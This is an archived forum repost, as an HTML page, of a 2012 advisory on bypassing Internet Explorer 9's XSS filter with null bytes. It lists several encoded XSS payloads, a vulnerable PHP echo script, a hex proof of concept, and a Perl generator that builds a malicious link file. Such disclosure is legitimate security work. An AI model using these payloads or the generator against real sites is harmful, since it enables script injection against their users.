@@ -1,0 +1,303 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Internet Explorer 9 XSS Filter Bypass</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Internet Explorer 9 XSS Filter Bypass</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2012-10-25 13:59:42
+
+<br>
+
+浏览：3472
+
+&nbsp;&nbsp;
+
+评论：2
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Internet Explorer 9 XSS Filter Bypass</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-10-25 13:59:42</span>
+<span class="meta_comments"><a href="articles-20968.html#comments">2</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">3472</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">00截断之前貌似没接触过，但是字符集编码导致被绕过之前研究的很多。<br>
+（大家可以研究下某已经被补的预警！）<br>
+<br>
+-------------------------------------------------------------------<br>
+Insight-labs公布的一些方法：<br>
+<br>
+&lt;script&gt;alert(1)&lt;/script&gt;&nbsp;&nbsp;<br>
+&lt;script/%00%00%00%00%00&gt;alert(1)&lt;/script&gt;&nbsp;&nbsp;<br>
+%00%00v%00%00&lt;script&gt;alert(1)&lt;/script&gt;&nbsp;&nbsp;<br>
+&lt;script/%00%00v%00%00&gt;alert(1)&lt;/script&gt;<br>
+<br>
+“;alert(1)//&nbsp;&nbsp;<br>
+%c0″;alert(%00)//&nbsp;&nbsp;<br>
+%c0″;//(%0dalert(1)//&nbsp;&nbsp;<br>
+%c0″;//(%0dalert(1)//&nbsp;&nbsp;<br>
+%c0″;//(%00%0dalert(1)//&nbsp;&nbsp;<br>
+%c0″//(%000000%0dalert(1)//<br>
+<br>
+<br>
+-------------------------------------------------------------------<br>
+<br>
+#################################################<br>
+Internet Explorer 9 XSS Filter Bypass<br>
+#################################################<br>
+ <br>
+Discovered by: Jean Pascal Pereira &lt;<a href="/cdn-cgi/l/email-protection#0d7d687f68647f6c4d7e686e6f6477236968"><span class="__cf_email__" data-cfemail="5c2c392e39352e3d1c2f393f3e3526723839">[email&nbsp;protected]</span></a>&gt;<br>
+ <br>
+Vendor information:<br>
+ <br>
+"Internet Explorer (formerly Microsoft Internet Explorer and Windows Internet Explorer, commonly<br>
+ <br>
+abbreviated IE or MSIE)<br>
+is a series of graphical web browsers developed by Microsoft and included as part of the Microsoft<br>
+ <br>
+Windows line of operating<br>
+systems, starting in 1995. It was first released as part of the add-on package Plus! for Windows 95<br>
+ <br>
+that year. Later versions<br>
+were available as free downloads, or in service packs, and included in the OEM service releases of<br>
+ <br>
+Windows 95 and later versions of Windows.."<br>
+ <br>
+Vendor URI: <a href="https://www.t00ls.com/" target="_blank">http://www.microsoft.com</a><br>
+ <br>
+#################################################<br>
+ <br>
+Issue: Cross Site Scripting Filter Bypass<br>
+ <br>
+-------------------------------------<br>
+ <br>
+Description:<br>
+ <br>
+The Internet Explorer 9 offers a feature to eliminate suspicious pattern passed to the website by a<br>
+ <br>
+parameter.<br>
+ <br>
+For example, we have the following script:<br>
+ <br>
+-------------------------------------<br>
+ <br>
+&lt;?php<br>
+ <br>
+echo $_GET['a'];<br>
+ <br>
+?&gt;<br>
+ <br>
+-------------------------------------<br>
+ <br>
+Let's call it "blah.php". Now we access the blah.php by using Internet Explorer 9 and try to execute a<br>
+ <br>
+malicious string:<br>
+ <br>
+http://localhost/ieb/blah.php?a=&lt;script&gt;alert(1)&lt;/script&gt;<br>
+ <br>
+After this, we receive the message "Internet Explorer has modified this page to help prevent cross-<br>
+ <br>
+site scripting".<br>
+ <br>
+The JavaScript won't be executed.<br>
+ <br>
+-------------------------------------<br>
+ <br>
+Proof Of Concept:<br>
+ <br>
+This trick may be known to some of you. Internet Explorer allows stripping tags by inserting<br>
+ <br>
+nullbytes.<br>
+ <br>
+For example, the following string will be executed:<br>
+ <br>
+3C 73 00 63 72 69 70 74 3E 61 6C 65 72 74 28 31 29 3C 2F 73 00 63 72 69 70 74 3E<br>
+ <br>
+Which is actually "&lt;s[NULL]cript&gt;alert(1)&lt;/s[NULL]cript&gt;".<br>
+ <br>
+However, we won't be able to insert the nullbytes directly in the URI. The following example won't<br>
+ <br>
+work:<br>
+ <br>
+http://localhost/ieb/blah.php?a=&lt;s%00cript&gt;alert(1)&lt;/s%00cript&gt;<br>
+ <br>
+But there is still another possibility. Grab a hex editor and create a file looking like the example<br>
+ <br>
+given below:<br>
+ <br>
+&lt;a href='http://localhost/ieb/blah.php?a=&lt;s[NULL]cript&gt;alert(1)&lt;/s[NULL]cript&gt;'&gt;Clickme&lt;/a&gt;<br>
+ <br>
+If you open the file and click the provided link, the script will be executed.<br>
+ <br>
+-------------------------------------<br>
+ <br>
+Exploit (for the lazy folks):<br>
+ <br>
+-------------------------------------<br>
+ <br>
+#!/usr/bin/perl<br>
+ <br>
+use strict;<br>
+use warnings;<br>
+ <br>
+# Internet Explorer 9 XSS Filter Bypass Generator<br>
+# Credit: Jean Pascal Pereira &lt;pereira[at]secbiz.de&gt;<br>
+# <a href="https://www.t00ls.com/" target="_blank">http://0xffe4.org</a><br>
+ <br>
+my $target&nbsp;&nbsp;= shift || die("No target defined");<br>
+my $payload = shift || die("No payload defined");<br>
+my $lnk_txt = shift || "Click me :)";<br>
+ <br>
+open(OUT, "&gt;:raw", "out.html");<br>
+ <br>
+print OUT "\x3C\x61\x20\x68\x72\x65\x66\x3D\x27";<br>
+ <br>
+print OUT $target;<br>
+ <br>
+print OUT "\x3C\x73\x00\x63\x72\x69\x70\x74\x3E";<br>
+ <br>
+print OUT $payload;<br>
+ <br>
+print OUT "\x3C\x2F\x73\x00\x63\x72\x69\x70\x74\x3E\x27\x3E";<br>
+ <br>
+print OUT $lnk_txt;<br>
+ <br>
+print OUT "\x3C\x2F\x61\x3E";<br>
+ <br>
+close(OUT);<br>
+ <br>
+-------------------------------------<br>
+ <br>
+Example usage is:<br>
+ <br>
+iefilter.pl <a href="https://www.t00ls.com/" target="_blank">http://www.example.com?var=</a> alert(1)<br>
+ <br>
+-------------------------------------<br>
+ <br>
+Note:<br>
+ <br>
+Exploitation via &lt;a href="ja[NULL]vascript:... links is also possible.<br>
+ <br>
+-------------------------------------<br>
+ <br>
+Solution:<br>
+ <br>
+Currently, no solution is available for this issue.<br>
+ <br>
+-------------------------------------<br>
+ <br>
+#################################################<br>
+ <br>
+&lt; <a href="https://www.t00ls.com/" target="_blank">http://0xffe4.org</a> &gt;<br>
+ <br>
+# 1337day.com [2012-10-25]</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
